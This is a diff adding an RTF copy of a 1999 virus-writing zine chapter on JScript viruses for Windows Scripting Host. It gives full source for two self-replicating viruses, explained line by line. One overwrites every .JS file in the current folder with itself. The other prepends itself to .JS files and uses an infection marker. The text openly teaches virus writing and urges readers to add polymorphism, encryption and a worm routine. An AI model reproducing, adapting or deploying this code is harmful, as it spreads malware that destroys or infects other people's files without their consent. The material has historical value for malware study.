@@ -1,0 +1,280 @@
+{\rtf1\ansi\deff0{\fonttbl{\f0\fmodern\fprq1\fcharset0 Courier New;}}
+{\colortbl ;\red192\green192\blue192;}
+\viewkind4\uc1\pard\cf1\lang3079\f0\fs16 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[\b LineZer0 Network 99\b0 ]=-=\par
+                                                      ?    ?    ?        \par
+                                                        ?  ____  \par
+                                                          /    \\ ?\par
+      \b A phreaky macro primer v0.1                     \b0 ?  / \\ _  \\  ?\par
+      .by jackie / Metaphase                            ( .\b o o\b0 .  ) ___\par
+                                                      __/   ^    \\/   \\\par
+                                                     /  \\___o____      \\\par
+=-=[ \b JScript\b0  ]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=\par
+\par
+     .Introduction to JScripts\par
+     .The 'JScript' basics\par
+     .The basic overwriting script\par
+     .The basic appender script\par
+\par
+\par
+   [ \b Music\b0  ]\par
+\par
+     .Vision of Disorder .Vision of Disorder\par
+\par
+\par
+\b .Introduction\par
+\b0\par
+    Hello and welcome to the JScript part. JScript is similar to javascript\par
+and included in the Windows Scripting Host. As you might remember from the\par
+VBS part that it is a Windows scripting language and so is JS. The first JS\par
+virus was written by me, and I think this is the very first paper about it.\par
+So, sit back, read and enjoy!\par
+\par
+\par
+\b .Basics\par
+\b0\par
+    Aight, first you have to install the Windows Scripting Host on your sys\par
+tem to make sure  that the JS files work.  You can  download  the WSH files\par
+somewhere in  the mircosoft site.  After installation,  every file with the\par
+extension .JS should get  executed automaticly  with this scripting engine.\par
+To make a new JScript file just  load your Notepad or  any other plain text\par
+text editor and save the file with the extension ' .JS '. Hmm, JScript is a\par
+real whore sometimes. ;) And not as easy as VBScript, but a nice infectable\par
+platform. And ops, what I may forgot, this is Java not Basic! ;)\par
+\par
+\par
+    To use the good  functions of JScript  you always  have to make ActiveX\par
+communications  with Windows.  The most common  ones used  in every JScript\par
+virus are the following.\par
+\par
+  var FSO=WScript.CreateObject("Scripting.FileSystemObject")\par
+\par
+    This function creates and ActiveX communication object with the Windows\par
+File System Object.  With this you  can now get  access on the  common file\par
+commands like copying files, etc.  Ok, that should be enough,  if you still\par
+want more information on  every command JScript offers just go and download\par
+the papers and help files on the microsoft's site.\par
+\par
+\par
+.The basic overwriting script\par
+\par
+    In this section you  will learn how to  write a very  basic overwriting\par
+script virus.  I just wrote a  kind of instructional  virus for that so you\par
+find just the basics in it.\par
+\par
+\i ---[ code starts here ]----------------------------------------------------\par
+\i0\par
+var FSO=WScript.CreateObject("Scripting.FileSystemObject")\par
+var PossibleFiles=new Enumerator(FSO.GetFolder(".").Files)\par
+\par
+for(;!PossibleFiles.atEnd();PossibleFiles.moveNext())\par
+ \{\par
+  if(FSO.GetExtensionName(PossibleFiles.item()).toUpperCase()=="JS")\par
+   \{\par
+    FSO.CopyFile(WScript.ScriptFullName, PossibleFiles.item(),1)\par
+   \}\par
+ \}\par
+\par
+\i ---[ code ends here ]------------------------------------------------------\par
+\i0\par
+    Now I will walk through the code for your better understanding.\par
+\par
+---------------------------------------------------------------------------\par
+var FSO=WScript.CreateObject("Scripting.FileSystemObject")\par
+---------------------------------------------------------------------------\par
+\par
+    Here we set the File System Object  into our object variable 'FSO'.  We\par
+need this object nearly the whole code.\par
+\par
+---------------------------------------------------------------------------\par
+var PossibleFiles=new Enumerator(FSO.GetFolder(".").Files)\par
+---------------------------------------------------------------------------\par
+\par
+    Here we make a collection of all files in the current dir.  Collections\par
+differ from arrays  in that the  members  of a collection  are not directly\par
+accessible.  Instead of  using indexes,  as you would with arrays,  you can\par
+only move  the current  item  pointer  to the first  or next  element  of a\par
+collection. \par
+\par
+---------------------------------------------------------------------------\par
+for(;!PossibleFiles.atEnd();PossibleFiles.moveNext())\par
+---------------------------------------------------------------------------\par
+\par
+    We make a loop in our collection, from the first to the last file. As I\par
+told you before, we use an index in our collection.\par
+\par
+---------------------------------------------------------------------------\par
+if(FSO.GetExtensionName(PossibleFiles.item()).toUpperCase()=="JS")\par
+\{\par
+FSO.CopyFile(WScript.ScriptFullName, PossibleFiles.item(),1)\par
+\}\par
+---------------------------------------------------------------------------\par
+\par
+    In our loop, we check if the extension is equal to ' JS '  and get sure\par
+that the file we  want to infect is a JScript file. ;)  For the case that a\par
+user wrote his extension this way 'Js' or something like that,  we make the\par
+extension  string  upper case.  If the file  is a JScript file  we copy the\par
+viral script file and overwrite the host file.\par
+\par
+\par
+    You can see that a basic overwriter in JScript takes a few line of code\par
+and it is not the big thing but overwriters are very lame so go on with the\par
+appenders!\par
+\par
+\par
+\b .The basic appender script\par
+\b0\par
+    As in binary viruses,  overwriters are the worse ones.  They are so de-\par
+structive. ;)  So one day someone thought about an  appending script virus.\par
+Well,  here I will also you just show how to write a basic appender with no\par
+special features like searchin in special folders or traversal routines. ;)\par
+Well,  I did a little cheesy graphic to show you how an script appender can\par
+look.\par
+\par
+  .------------.               .------------.\par
+  | Normal .JS |  -> Virus ->  |   Marker   |  If a virus  finds a clean JS\par
+  `------------\'b4               .------------.  file it will write a marker,\par
+                               | Viral Code |  the viral code,  an end mark\par
+                               .------------.  and last  but not  least the\par
+                               |  End Mark  |  previous  code  of  the host\par
+                               .------------.  into the host file.\par
+                               | Host Code  |\par
+                               `------------\'b4\par
+    As you see, very easy!\par
+\par
+\i ---[ code starts here ]----------------------------------------------------\par
+\i0  \par
+// jScriptAppDemo\par
+\par
+var FSO=WScript.CreateObject("Scripting.FileSystemObject")\par
+var OurFile=FSO.OpenTextFile(WScript.ScriptFullName,1)\par
+var OurCode=OurFile.Read(767)\par
+OurFile.Close()\par
+\par
+var PossibleFiles=new Enumerator(FSO.GetFolder(".").Files)\par
+\par
+for(;!PossibleFiles.atEnd();PossibleFiles.moveNext())\par
+ \{\par
+  if(FSO.GetExtensionName(PossibleFiles.item()).toUpperCase()=="JS")\par
+   \{\par
+    var VictimFile=FSO.OpenTextFile(PossibleFiles.item().path,1)\par
+    var Marker=VictimFile.Read(17)\par
+    var VictimCode=Marker+VictimFile.ReadAll()\par
+    VictimFile.Close()\par
+\par
+    if(Marker!="// jScriptAppDemo")\par
+     \{\par
+      var VictimFile=FSO.OpenTextFile(PossibleFiles.item().path,2)\par
+      VictimFile.Write(OurCode+VictimCode)\par
+      VictimFile.Close()\par
+     \}\par
+   \}\par
+ \}\par
+//->\par
+\par
+\i ---[ code ends here ]------------------------------------------------------\par
+\i0\par
+    That you now better understand what I wrote here,  I will now walk as I\par
+always do step by step through the code.\par
+\par
+---------------------------------------------------------------------------\par
+// jScriptAppDemo\par
+---------------------------------------------------------------------------\par
+\par
+    This string here (// jScriptAppDemo) is our infection marker. With this\par
+first line we check if the file is already infected.  The length of our mar\par
+ker is 17 characters, we need it later in code.\par
+\par
+---------------------------------------------------------------------------\par
+var FSO=WScript.CreateObject("Scripting.FileSystemObject")\par
+---------------------------------------------------------------------------\par
+\par
+    Here we set the File System Object  into our object variable 'FSO'.  We\par
+need this object nearly the whole code.\par
+\par
+---------------------------------------------------------------------------\par
+var OurFile=FSO.OpenTextFile(WScript.ScriptFullName,1)\par
+var OurCode=OurFile.Read(767)\par
+OurFile.Close()\par
+---------------------------------------------------------------------------\par
+\par
+    The next three lines of code do open the host file,  read the first 767\par
+characters out,  which is the length of our virus and  close it afterwards.\par
+The effective length of the virus is 767 characters and we don't really ap-\par
+pend to code after the file, we set it at the beginning. So if we are in an\par
+already infected file, we read our viral code, which is 767 char's long out\par
+and leave the normal code of the file alone.\par
+\par
+---------------------------------------------------------------------------\par
+var PossibleFiles=new Enumerator(FSO.GetFolder(".").Files)\par
+---------------------------------------------------------------------------\par
+\par
+    Here we make a collection of all files in the current dir.  Collections\par
+differ from arrays  in that the  members  of a collection  are not directly\par
+accessible.  Instead of  using indexes,  as you would with arrays,  you can\par
+only move  the current  item  pointer  to the first  or next  element  of a\par
+collection. \par
+\par
+---------------------------------------------------------------------------\par
+for(;!PossibleFiles.atEnd();PossibleFiles.moveNext())\par
+---------------------------------------------------------------------------\par
+\par
+    We make a loop in our collection, from the first to the last file. As I\par
+told you before, we use an index in our collection.\par
+\par
+---------------------------------------------------------------------------\par
+if(FSO.GetExtensionName(PossibleFiles.item()).toUpperCase()=="JS")\par
+---------------------------------------------------------------------------\par
+\par
+    In our loop, we check if the extension is equal to ' JS '  and get sure\par
+that the file we  want to infect is a JScript file. ;)  For the case that a\par
+user wrote his extension this way 'Js' or something like that,  we make the\par
+extension  string  upper case.  If the file  is a JScript  file we continue\par
+with the following code.\par
+\par
+---------------------------------------------------------------------------\par
+var VictimFile=FSO.OpenTextFile(PossibleFiles.item().path,1)\par
+var Marker=VictimFile.Read(17)\par
+var VictimCode=Marker+VictimFile.ReadAll()\par
+VictimFile.Close()\par
+---------------------------------------------------------------------------\par
+\par
+    If we found a file that fits, we open it and read out the first 17 cha-\par
+racters and save it into the variable 'Marker'. We need it later to check a\par
+previous infection. Next, we save the contents of the variable 'Marker' and\par
+the rest of the file into the string 'VictimCode'. Close the file after all\par
+is done.\par
+\par
+---------------------------------------------------------------------------\par
+if(Marker!="// jScriptAppDemo")\par
+\{\par
+var VictimFile=FSO.OpenTextFile(PossibleFiles.item().path,2)\par
+VictimFile.Write(OurCode+VictimCode)\par
+VictimFile.Close()\par
+\}\par
+---------------------------------------------------------------------------\par
+\par
+    Here we check if the first 17 characters of the possible file are equal\par
+to our marker,  if they are not we open our victim  file for writing and do\par
+write our viral  code and the original code  of the victim file into it and\par
+of course close it, else we do nothing.\par
+\par
+---------------------------------------------------------------------------\par
+//->\par
+---------------------------------------------------------------------------\par
+\par
+    Well, this here is important,  after this marker the code of the victim\par
+file will be stored.\par
+\par
+\par
+    As you see,  writing an  JScript virus  is not the big thing.  The only\par
+difference to VBScript  is the syntax, I am sure you will get it. With this\par
+little nice scripting language you can write Windows - only viruses and you\par
+have really a big control over the whole Windows system. Just play around a\par
+bit with this! A good idea would be adding polymorphism or encryption and a\par
+worm routine. Well, just give it a try! Spotlight on Cross Application!\par
+\par
+                              -End Of Part #9-\par
+\par
+=-=[\b EOF\b0 ]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[\b LineZer0 Network 99\b0 ]=-=\par
+}
+ 
